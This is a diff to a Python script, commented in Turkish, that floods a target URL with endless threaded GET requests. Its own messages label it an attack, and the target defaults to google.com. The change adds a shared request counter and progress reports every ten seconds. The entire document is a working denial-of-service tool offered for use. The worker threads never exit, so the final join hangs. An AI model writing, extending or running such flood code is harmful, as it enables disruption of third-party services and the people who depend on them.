@@ -7,13 +7,18 @@ import os
 # Hedef URL'yi ortam değişkeninden alıyoruz
 TARGET_URL = os.getenv('TARGET_URL', 'https://www.google.com')
 
-# Thread sayısını komut satırından alıyoruz
+# Thread sayısını ortam değişkeninden alıyoruz
 NUM_THREADS = int(os.getenv('THREADS', '10'))
+
+# Global sayaç (kaç istek yapıldığını görmek için)
+request_count = 0
+lock = threading.Lock()
 
 def send_request():
     """
     Tek bir thread tarafından çalıştırılacak istek fonksiyonu.
     """
+    global request_count
     while True:
         try:
             headers = {
@@ -22,6 +27,11 @@ def send_request():
             }
             # GET isteği gönderiyoruz. 
             response = requests.get(TARGET_URL, headers=headers, timeout=2)
+            
+            # Başarılı ise sayacı artır
+            with lock:
+                request_count += 1
+                
         except Exception:
             pass
 
@@ -33,20 +43,29 @@ def start_attack(duration_seconds):
     print(f"[+] Saldırı başlatılıyor: {TARGET_URL}")
     print(f"[+] Thread sayısı: {NUM_THREADS}")
     print(f"[+] Süre: {duration_seconds} saniye")
+    print("[+] Saldırı başladı!")
 
     for i in range(NUM_THREADS):
         t = threading.Thread(target=send_request)
         t.start()
         threads.append(t)
 
-    # Belirtilen süre kadar bekle
-    time.sleep(duration_seconds)
+    # Her 10 saniyede bir durumu yazdır
+    start_time = time.time()
+    while time.time() - start_time < duration_seconds:
+        time.sleep(10)
+        with lock:
+            current_count = request_count
+        print(f"[+] Şu ana kadar gönderilen istek: {current_count}")
 
-    # Thread'leri temizle
+    # Süre dolduğunda thread'leri temizle
     print("[+] Saldırı süresi doldu. Thread'ler durduruluyor...")
     for t in threads:
         t.join()
-
+    
+    with lock:
+        final_count = request_count
+    print(f"[+] Toplam gönderilen istek: {final_count}")
     print("[+] İşlem tamamlandı.")
 
 if __name__ == "__main__":
